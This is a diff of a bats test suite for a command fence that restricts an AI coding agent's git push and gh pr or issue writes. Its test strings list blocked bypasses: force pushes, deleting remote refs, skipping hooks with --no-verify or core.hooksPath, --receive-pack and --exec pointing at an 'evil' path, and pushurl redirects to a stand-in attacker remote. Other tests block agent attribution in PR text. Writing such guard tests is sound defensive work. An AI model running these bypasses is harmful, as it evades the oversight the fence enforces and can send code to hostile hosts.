+        AGENT_UNFENCE=remote run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "remote does not lift a chained push after an ssh" {
@@ -1206,74 +786,17 @@ git push"
 # name. the forms that rewrite or delete remote refs, skip pre-push, push in
 # bulk, or name a url or path stay blocked under every capability.
 
-@test "push allows bare git push" {
-    AGENT_UNFENCE=push run fire "git push"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows git push origin <branch>" {
-    AGENT_UNFENCE=push run fire "git push origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows git push -u origin <branch>" {
-    AGENT_UNFENCE=push run fire "git push -u origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows --set-upstream" {
-    AGENT_UNFENCE=push run fire "git push --set-upstream origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows a HEAD:refs/heads refspec" {
-    AGENT_UNFENCE=push run fire "git push origin HEAD:refs/heads/feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows a branch:branch refspec" {
-    AGENT_UNFENCE=push run fire "git push origin feature/x:feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows quiet, verbose and dry-run flags" {
-    AGENT_UNFENCE=push run fire "git push -q -v --dry-run origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows -n (dry-run)" {
-    AGENT_UNFENCE=push run fire "git push -n origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows --no-follow-tags" {
-    AGENT_UNFENCE=push run fire "git push --no-follow-tags origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows -o push options" {
-    AGENT_UNFENCE=push run fire "git push -o ci.skip origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows a push chained after a commit" {
-    AGENT_UNFENCE=push run fire "git commit -m 'feat: x' && git push"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows git push behind a stripped -C" {
-    AGENT_UNFENCE=push run fire "git -C /tmp/ai/repo push origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows git push behind -c of an unrelated key" {
-    AGENT_UNFENCE=push run fire "git -c user.name=U push origin feature/x"
-    [ "$status" -eq 0 ]
-}
-
-@test "push allows a folded double-space git push" {
-    AGENT_UNFENCE=push run fire "git  push origin feature/x"
-    [ "$status" -eq 0 ]
+@test "push allows the plain, refspec, flag and wrapped forms of a fast-forward push" {
+    for cmd in "git push" "git push origin feature/x" "git push -u origin feature/x" \
+        "git push --set-upstream origin feature/x" "git push origin HEAD:refs/heads/feature/x" \
+        "git push origin feature/x:feature/x" "git push -q -v --dry-run origin feature/x" \
+        "git push -n origin feature/x" "git push --no-follow-tags origin feature/x" \
+        "git push -o ci.skip origin feature/x" "git commit -m 'feat: x' && git push" \
+        "git -C /tmp/ai/repo push origin feature/x" "git -c user.name=U push origin feature/x" \
+        "git  push origin feature/x"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 @test "push allows a line-continued git push" {
@@ -1284,51 +807,15 @@ origin feature/x"
 
 # force -- every spelling
 
-@test "push does not lift --force" {
-    AGENT_UNFENCE=push run fire "git push --force origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --force after the refspec" {
-    AGENT_UNFENCE=push run fire "git push origin feature/x --force"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift -f" {
-    AGENT_UNFENCE=push run fire "git push -f origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift -f combined with -u (either order)" {
-    AGENT_UNFENCE=push run fire "git push -fu origin feature/x"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=push run fire "git push -uf origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --force-with-lease" {
-    AGENT_UNFENCE=push run fire "git push --force-with-lease origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --force-with-lease=<ref>:<sha>" {
-    AGENT_UNFENCE=push run fire "git push --force-with-lease=feature/x:abc123 origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --force-if-includes" {
-    AGENT_UNFENCE=push run fire "git push --force-with-lease --force-if-includes origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a +refspec" {
-    AGENT_UNFENCE=push run fire "git push origin +feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a +HEAD:branch refspec" {
-    AGENT_UNFENCE=push run fire "git push origin +HEAD:main"
-    [ "$status" -eq 2 ]
+@test "push does not lift any spelling of force" {
+    for cmd in "git push --force origin feature/x" "git push origin feature/x --force" \
+        "git push -f origin feature/x" "git push -fu origin feature/x" "git push -uf origin feature/x" \
+        "git push --force-with-lease origin feature/x" "git push --force-with-lease=feature/x:abc123 origin feature/x" \
+        "git push --force-with-lease --force-if-includes origin feature/x" \
+        "git push origin +feature/x" "git push origin +HEAD:main"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "push does not lift a line-continued --force" {
@@ -1339,24 +826,12 @@ origin feature/x"
 
 # delete
 
-@test "push does not lift --delete" {
-    AGENT_UNFENCE=push run fire "git push --delete origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift -d" {
-    AGENT_UNFENCE=push run fire "git push -d origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a :branch delete refspec" {
-    AGENT_UNFENCE=push run fire "git push origin :feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a bare : (push all matching)" {
-    AGENT_UNFENCE=push run fire "git push origin :"
-    [ "$status" -eq 2 ]
+@test "push does not lift any spelling of delete" {
+    for cmd in "git push --delete origin feature/x" "git push -d origin feature/x" \
+        "git push origin :feature/x" "git push origin :"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "push does not lift an scp-style or bare-path remote" {
@@ -1392,46 +867,22 @@ origin feature/x"
 
 # bulk
 
-@test "push does not lift --mirror" {
-    AGENT_UNFENCE=push run fire "git push --mirror origin"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --prune" {
-    AGENT_UNFENCE=push run fire "git push --prune origin"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --all" {
-    AGENT_UNFENCE=push run fire "git push --all origin"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --branches" {
-    AGENT_UNFENCE=push run fire "git push --branches origin"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --tags" {
-    AGENT_UNFENCE=push run fire "git push --tags origin"
-    [ "$status" -eq 2 ]
+@test "push does not lift bulk forms" {
+    for cmd in "git push --mirror origin" "git push --prune origin" "git push --all origin" \
+        "git push --branches origin" "git push --tags origin"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # git accepts any unambiguous prefix of a long option
 
 @test "push does not lift abbreviated long options" {
     local abbrev
-    for abbrev in --force-w --force-with --force-i --de --del --dele --m --mi --mirr --pru --prun --al --b --br --branch --ta --tag --no-veri --no-verif --rece --receive --e --ex --exe --rep; do
+    for abbrev in --force-w --force-with --force-i --for --forc --de --del --dele --m --mi --mirr --pru --prun --al --b --br --branch --ta --tag --no-veri --no-verif --rece --receive --e --ex --exe --rep; do
         AGENT_UNFENCE=push run fire "git push $abbrev origin feature/x"
         [ "$status" -eq 2 ] || { echo "not blocked: $abbrev"; return 1; }
     done
-}
-
-@test "push does not lift the ambiguous --for / --forc spellings either" {
-    AGENT_UNFENCE=push run fire "git push --for origin feature/x"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=push run fire "git push --forc origin feature/x"
-    [ "$status" -eq 2 ]
 }
 
 @test "push keeps the harmless long options that share a prefix" {
@@ -1480,24 +931,13 @@ origin feature/x"
 
 # plumbing that skips pre-push
 
-@test "push does not lift git send-pack" {
-    AGENT_UNFENCE=push run fire "git send-pack origin feature/x"
-    [ "$status" -eq 2 ]
+@test "push does not lift send-pack, http-push or the remote transport helpers" {
+    for cmd in "git send-pack origin feature/x" "git http-push https://host/o/r.git feature/x" \
+        "git remote-https origin" "git-remote-https origin https://host/o/r.git" "git remote-ssh origin"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
     run fire "git send-pack --force origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift git http-push" {
-    AGENT_UNFENCE=push run fire "git http-push https://host/o/r.git feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift the remote transport helpers" {
-    AGENT_UNFENCE=push run fire "git remote-https origin"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=push run fire "git-remote-https origin https://host/o/r.git"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=push run fire "git remote-ssh origin"
     [ "$status" -eq 2 ]
 }
 
@@ -1582,13 +1022,15 @@ origin feature/x"
 @test "harmless git env stays allowed" {
     AGENT_UNFENCE=push run fire "GIT_TRACE=1 GIT_CURL_VERBOSE=1 git push origin feature/x"
     [ "$status" -eq 0 ]
+    AGENT_UNFENCE=push run fire "env GIT_TRACE=1 git push origin feature/x"
+    [ "$status" -eq 0 ]
     run fire "GIT_AUTHOR_NAME=t GIT_PAGER=cat git log -1"
     [ "$status" -eq 0 ]
     run fire "GIT_EDITOR=true git commit -m 'feat: x'"
     [ "$status" -eq 0 ]
 }
 
-@test "env vars that only end in HOME or PATH stay allowed" {
+@test "HOME and PATH overrides are fenced, longer names ending in them are not" {
     run fire "env XDG_CACHE_HOME=/tmp/ai/cache go test ./..."
     [ "$status" -eq 0 ]
     run fire "export CARGO_HOME=/tmp/ai/cargo; git status"
@@ -1609,6 +1051,7 @@ origin feature/x"
     [[ "$output" == *"HOME="* && "$output" != *"XDG_CONFIG_HOME"* ]] || { echo "unnamed: $output"; false; }
 }
 
+# REGRESSION: container exec env flags were fenced as the local git env
 @test "a container exec's payload and env flags don't reach the git env fence" {
     local cmd
     for cmd in \
@@ -1706,121 +1149,40 @@ origin feature/x"
     [ "$status" -eq 2 ]
 }
 
-@test "an env prefix that leaves the markers alone stays allowed" {
-    AGENT_UNFENCE=push run fire "env GIT_TRACE=1 git push origin feature/x"
-    [ "$status" -eq 0 ]
-    run fire "env -u FOO make test"
-    [ "$status" -eq 0 ]
-}
-
 # hook and remote-side bypasses
 
-@test "push does not lift --no-verify" {
-    AGENT_UNFENCE=push run fire "git push --no-verify origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift -c core.hooksPath" {
-    AGENT_UNFENCE=push run fire "git -c core.hooksPath=/dev/null push origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --receive-pack" {
-    AGENT_UNFENCE=push run fire "git push --receive-pack=/tmp/ai/evil origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --exec" {
-    AGENT_UNFENCE=push run fire "git push --exec=/tmp/ai/evil origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --repo" {
-    AGENT_UNFENCE=push run fire "git push --repo=https://github.com/o/r.git feature/x"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=push run fire "git push --repo origin feature/x"
-    [ "$status" -eq 2 ]
+@test "push does not lift hook bypasses, --repo or --exec and --receive-pack" {
+    for cmd in "git push --no-verify origin feature/x" "git -c core.hooksPath=/dev/null push origin feature/x" \
+        "git push --receive-pack=/tmp/ai/evil origin feature/x" "git push --exec=/tmp/ai/evil origin feature/x" \
+        "git push --repo=https://github.com/o/r.git feature/x" "git push --repo origin feature/x"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # targets that are not a configured remote name
 
-@test "push does not lift an https url target" {
-    AGENT_UNFENCE=push run fire "git push https://github.com/o/r.git feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift an scp-style url target" {
-    AGENT_UNFENCE=push run fire "git push git@github.com:o/r.git feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift an ssh:// url target" {
-    AGENT_UNFENCE=push run fire "git push ssh://git@host/o/r feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a file:// url target" {
-    AGENT_UNFENCE=push run fire "git push file:///tmp/ai/bare.git feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift an absolute path target" {
-    AGENT_UNFENCE=push run fire "git push /tmp/ai/bare.git feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a relative path target" {
-    AGENT_UNFENCE=push run fire "git push ./bare feature/x"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=push run fire "git push ../bare feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a tilde path target" {
-    AGENT_UNFENCE=push run fire "git push ~/bare feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a bare-repo-looking .git target" {
-    AGENT_UNFENCE=push run fire "git push evil.git feature/x"
-    [ "$status" -eq 2 ]
+@test "push does not lift a url, scp-style, path or .git target" {
+    for cmd in "git push https://github.com/o/r.git feature/x" "git push git@github.com:o/r.git feature/x" \
+        "git push ssh://git@host/o/r feature/x" "git push file:///tmp/ai/bare.git feature/x" \
+        "git push /tmp/ai/bare.git feature/x" "git push ./bare feature/x" "git push ../bare feature/x" \
+        "git push ~/bare feature/x" "git push evil.git feature/x"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # one-shot config that redirects or widens the push
 
-@test "push does not lift -c remote.<r>.pushurl" {
-    AGENT_UNFENCE=push run fire "git -c remote.origin.pushurl=git@evil:o/r.git push origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift a glued -cremote.<r>.url" {
-    AGENT_UNFENCE=push run fire "git -cremote.origin.url=git@evil:o/r.git push origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift -c url.<base>.pushInsteadOf" {
-    AGENT_UNFENCE=push run fire "git -c url.git@evil:.pushInsteadOf=git@github.com: push origin feature/x"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift -c push.default=matching" {
-    AGENT_UNFENCE=push run fire "git -c push.default=matching push"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift -c branch.<b>.pushRemote" {
-    AGENT_UNFENCE=push run fire "git -c branch.main.pushRemote=evil push"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift -c remote.pushDefault" {
-    AGENT_UNFENCE=push run fire "git -c remote.pushDefault=evil push"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift --config-env=remote.<r>.pushurl" {
-    AGENT_UNFENCE=push run fire "git --config-env=remote.origin.pushurl=EVIL push origin feature/x"
-    [ "$status" -eq 2 ]
+@test "push does not lift one-shot config that redirects or widens the push" {
+    for cmd in "git -c remote.origin.pushurl=git@evil:o/r.git push origin feature/x" \
+        "git -cremote.origin.url=git@evil:o/r.git push origin feature/x" \
+        "git -c url.git@evil:.pushInsteadOf=git@github.com: push origin feature/x" \
+        "git -c push.default=matching push" "git -c branch.main.pushRemote=evil push" \
+        "git -c remote.pushDefault=evil push" "git --config-env=remote.origin.pushurl=EVIL push origin feature/x"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "a -c push.* one-shot on a non-push subcommand stays allowed" {
@@ -1848,34 +1210,12 @@ git push git@evil:o/r.git feature/x"
 
 # push lifts push only
 
-@test "push does not lift git tag" {
-    AGENT_UNFENCE=push run fire "git tag v1.0"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift the branch category" {
-    AGENT_UNFENCE=push run fire "git switch main"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift the history category" {
-    AGENT_UNFENCE=push run fire "git rebase main"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift git remote add" {
-    AGENT_UNFENCE=push run fire "git remote add evil git@evil:o/r.git"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift git config of a push key" {
-    AGENT_UNFENCE=push run fire "git config push.default matching"
-    [ "$status" -eq 2 ]
-}
-
-@test "push does not lift gh pr create" {
-    AGENT_UNFENCE=push run fire "gh pr create --fill"
-    [ "$status" -eq 2 ]
+@test "push does not lift other categories" {
+    for cmd in "git tag v1.0" "git switch main" "git rebase main" "git remote add evil git@evil:o/r.git" \
+        "git config push.default matching" "gh pr create --fill"; do
+        AGENT_UNFENCE=push run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "push composes with other capabilities" {
@@ -1918,7 +1258,7 @@ git push git@evil:o/r.git feature/x"
 @test "the hard push fence does not name a capability" {
     AGENT_UNFENCE=push run fire "git push --force origin feature/x"
     [ "$status" -eq 2 ]
-    [[ "$output" != *"AGENT_UNFENCE=push"* ]]
+    [[ "$output" != *"AGENT_UNFENCE=push"* ]] || false
     [[ "$output" == *"every capability"* ]]
 }
 
@@ -1941,52 +1281,23 @@ git push git@evil:o/r.git feature/x"
 # or a file -- is ascii with no agent attribution. every other gh write, and
 # git push, stay where they were.
 
-@test "pr allows gh pr create with a conventional title" {
-    AGENT_UNFENCE=pr run fire "gh pr create --title 'feat: thing' --body 'does x'"
-    [ "$status" -eq 0 ]
+@test "pr allows gh pr create with a conventional title, in any quoting" {
+    for cmd in "gh pr create --title 'feat: thing' --body 'does x'" "gh pr create -t 'fix(hooks): thing' -b 'body'" \
+        "gh pr create --title='docs: thing' --body='b'" "gh pr create -t \"chore: thing\" -b b" \
+        "gh pr create -t refactor: -b b" "gh pr create -t 'feat!: break' -b b" \
+        "gh pr create -t 'fix?: unverified' -b b"; do
+        AGENT_UNFENCE=pr run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
-@test "pr allows the -t / -b short flags" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'fix(hooks): thing' -b 'body'"
-    [ "$status" -eq 0 ]
-}
-
-@test "pr allows the --title= form" {
-    AGENT_UNFENCE=pr run fire "gh pr create --title='docs: thing' --body='b'"
-    [ "$status" -eq 0 ]
-}
-
-@test "pr allows double-quoted and unquoted titles" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t \"chore: thing\" -b b"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=pr run fire "gh pr create -t refactor: -b b"
-    [ "$status" -eq 0 ]
-}
-
-@test "pr allows the ! and ? suffix markers" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat!: break' -b b"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'fix?: unverified' -b b"
-    [ "$status" -eq 0 ]
-}
-
-@test "pr allows --fill and its variants" {
-    AGENT_UNFENCE=pr run fire "gh pr create --fill"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=pr run fire "gh pr create -f"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=pr run fire "gh pr create --fill-first --draft"
-    [ "$status" -eq 0 ]
-}
-
-@test "pr allows --web" {
-    AGENT_UNFENCE=pr run fire "gh pr create --web"
-    [ "$status" -eq 0 ]
-}
-
-@test "pr allows --base / --head / reviewers / labels" {
-    AGENT_UNFENCE=pr run fire "gh pr create --fill --base main --head feature/x -r someone -l bug -a @me"
-    [ "$status" -eq 0 ]
+@test "pr allows --fill, --web and reviewer / label / base flags" {
+    for cmd in "gh pr create --fill" "gh pr create -f" "gh pr create --fill-first --draft" \
+        "gh pr create --web" "gh pr create --fill --base main --head feature/x -r someone -l bug -a @me" \
+        "gh  pr  create --fill"; do
+        AGENT_UNFENCE=pr run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 @test "pr allows a heredoc body" {
@@ -2021,11 +1332,6 @@ EOF
     [ "$status" -eq 0 ]
 }
 
-@test "pr allows a folded double-space gh pr create" {
-    AGENT_UNFENCE=pr run fire "gh  pr  create --fill"
-    [ "$status" -eq 0 ]
-}
-
 # not without the capability
 
 @test "gh pr create stays blocked without the capability" {
@@ -2036,38 +1342,21 @@ EOF
 
 # current repo only
 
-@test "pr does not lift -R" {
-    AGENT_UNFENCE=pr run fire "gh pr create --fill -R o/r"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr does not lift --repo" {
-    AGENT_UNFENCE=pr run fire "gh pr create --fill --repo o/r"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=pr run fire "gh pr create --fill --repo=o/r"
-    [ "$status" -eq 2 ]
+@test "pr does not lift -R or --repo" {
+    for cmd in "gh pr create --fill -R o/r" "gh pr create --fill --repo o/r" "gh pr create --fill --repo=o/r"; do
+        AGENT_UNFENCE=pr run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # title
 
 @test "pr blocks a title without a conventional prefix" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'Add thing' -b b"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks a capitalised prefix" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'Feat: thing' -b b"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks a prefix without the space after the colon" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat:thing' -b b"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks a prefix that is only a prefix of a type" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feature: thing' -b b"
-    [ "$status" -eq 2 ]
+    for cmd in "gh pr create -t 'Add thing' -b b" "gh pr create -t 'Feat: thing' -b b" \
+        "gh pr create -t 'feat:thing' -b b" "gh pr create -t 'feature: thing' -b b"; do
+        AGENT_UNFENCE=pr run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "pr blocks a title built by command substitution" {
@@ -2342,48 +1631,25 @@ Generated with [Claude Code](https://claude.com/claude-code)'"
     [ "$status" -eq 2 ]
 }
 
-@test "pr blocks attribution regardless of case" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: x' -b 'co-authored-by: someone'"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks an em-dash in the body" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: x' -b 'a $(printf '\342\200\224') b'"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks an emoji in the body" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: x' -b '$(printf '\360\237\244\226') generated'"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks a curly quote in the title" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: $(printf '\342\200\234')x$(printf '\342\200\235')' -b b"
-    [ "$status" -eq 2 ]
+@test "pr blocks attribution regardless of case, and non-ascii in body or title" {
+    for cmd in "gh pr create -t 'feat: x' -b 'co-authored-by: someone'" \
+        "gh pr create -t 'feat: x' -b 'a $(printf '\342\200\224') b'" \
+        "gh pr create -t 'feat: x' -b '$(printf '\360\237\244\226') generated'" \
+        "gh pr create -t 'feat: $(printf '\342\200\234')x$(printf '\342\200\235')' -b b"; do
+        AGENT_UNFENCE=pr run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 # body file
 
-@test "pr blocks a relative body file" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: x' --body-file body.md"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks a body file from stdin" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: x' --body-file -"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks a body file under an unexpanded variable" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: x' --body-file \$HOME/body.md"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: x' --body-file ~/body.md"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr blocks an unreadable body file" {
-    AGENT_UNFENCE=pr run fire "gh pr create -t 'feat: x' --body-file $BATS_TEST_TMPDIR/missing.md"
-    [ "$status" -eq 2 ]
+@test "pr blocks a relative, stdin, unexpanded or unreadable body file" {
+    for cmd in "gh pr create -t 'feat: x' --body-file body.md" "gh pr create -t 'feat: x' --body-file -" \
+        "gh pr create -t 'feat: x' --body-file \$HOME/body.md" "gh pr create -t 'feat: x' --body-file ~/body.md" \
+        "gh pr create -t 'feat: x' --body-file $BATS_TEST_TMPDIR/missing.md"; do
+        AGENT_UNFENCE=pr run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "pr blocks a body file carrying attribution" {
@@ -2400,37 +1666,15 @@ Generated with [Claude Code](https://claude.com/claude-code)'"
 
 # pr lifts gh pr create only
 
-@test "pr does not lift gh pr comment / ready / close" {
-    AGENT_UNFENCE=pr run fire "gh pr comment 1 --body x"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=pr run fire "gh pr ready 1"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=pr run fire "gh pr close 1"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr does not lift gh pr merge" {
-    AGENT_UNFENCE=pr run fire "gh pr merge 1"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=pr run fire "gh pr create --fill && gh pr merge --auto"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr does not lift gh issue create" {
-    AGENT_UNFENCE=pr run fire "gh issue create --title x --body y"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr does not lift a gh api pull-request write" {
-    AGENT_UNFENCE=pr run fire "gh api repos/o/r/pulls -f title=x -f head=b -f base=main"
-    [ "$status" -eq 2 ]
-    AGENT_UNFENCE=pr run fire "gh api -X POST repos/o/r/pulls --input body.json"
-    [ "$status" -eq 2 ]
-}
-
-@test "pr does not lift a createPullRequest graphql mutation" {
-    AGENT_UNFENCE=pr run fire "gh api graphql -f query='mutation { createPullRequest(input: {}) { clientMutationId } }'"
-    [ "$status" -eq 2 ]
+@test "pr does not lift other gh writes, pull-request API writes included" {
+    for cmd in "gh pr comment 1 --body x" "gh pr ready 1" "gh pr close 1" "gh pr merge 1" \
+        "gh pr create --fill && gh pr merge --auto" "gh issue create --title x --body y" \
+        "gh api repos/o/r/pulls -f title=x -f head=b -f base=main" \
+        "gh api -X POST repos/o/r/pulls --input body.json" \
+        "gh api graphql -f query='mutation { createPullRequest(input: {}) { clientMutationId } }'"; do
+        AGENT_UNFENCE=pr run fire "$cmd"
+        [ "$status" -eq 2 ] || { echo "allowed: $cmd"; false; }
+    done
 }
 
 @test "pr does not lift git push" {
@@ -2470,16 +1714,12 @@ Generated with [Claude Code](https://claude.com/claude-code)'"
 # pr also lifts gh pr edit, title and body only, under the create rules
 
 @test "pr allows gh pr edit of the title and body" {
-    AGENT_UNFENCE=pr run fire "gh pr edit --title 'feat: better title'"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=pr run fire "gh pr edit 12 --body 'updated'"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=pr run fire "gh pr edit feature/x -t 'fix(hooks): x' -b 'y'"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=pr run fire "gh pr edit https://github.com/o/r/pull/12 --title='docs: x' --body='y'"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=pr run fire "gh pr edit -t'chore: x'"
-    [ "$status" -eq 0 ]
+    for cmd in "gh pr edit --title 'feat: better title'" "gh pr edit 12 --body 'updated'" \
+        "gh pr edit feature/x -t 'fix(hooks): x' -b 'y'" \
+        "gh pr edit https://github.com/o/r/pull/12 --title='docs: x' --body='y'" "gh pr edit -t'chore: x'"; do
+        AGENT_UNFENCE=pr run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 @test "pr allows gh pr edit with a heredoc body full of markdown" {
@@ -2606,18 +1846,12 @@ EOF
     [ "$status" -eq 0 ]
 }
 
-@test "issue allows --web, labels, assignees, milestones" {
-    AGENT_UNFENCE=issue run fire "gh issue create --web"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=issue run fire "gh issue create -t x -b y -l bug -a @me -m v1.0"
-    [ "$status" -eq 0 ]
-    AGENT_UNFENCE=issue run fire "gh issue create -wt x -b y"
-    [ "$status" -eq 0 ]
-}
-
-@test "issue allows gh issue create after a read on the same line" {
-    AGENT_UNFENCE=issue run fire "gh issue list --state open && gh issue create -t x -b y"
-    [ "$status" -eq 0 ]
+@test "issue allows --web, labels, assignees, milestones, and after a read on the same line" {
+    for cmd in "gh issue create --web" "gh issue create -t x -b y -l bug -a @me -m v1.0" \
+        "gh issue create -wt x -b y" "gh issue list --state open && gh issue create -t x -b y"; do
+        AGENT_UNFENCE=issue run fire "$cmd"
+        [ "$status" -eq 0 ] || { echo "blocked: $cmd"; false; }
+    done
 }
 
 @test "gh issue create stays blocked without the capability" {
@@ -2626,15 +1860,12 @@ EOF
     [[ "$output" == *"AGENT_UNFENCE=issue"* ]]
 }
 
-@test "issue does not lift -R / --repo" {
-    AGENT_UNFENCE=issue run fire "gh issue create -t x -b y -R o/r"
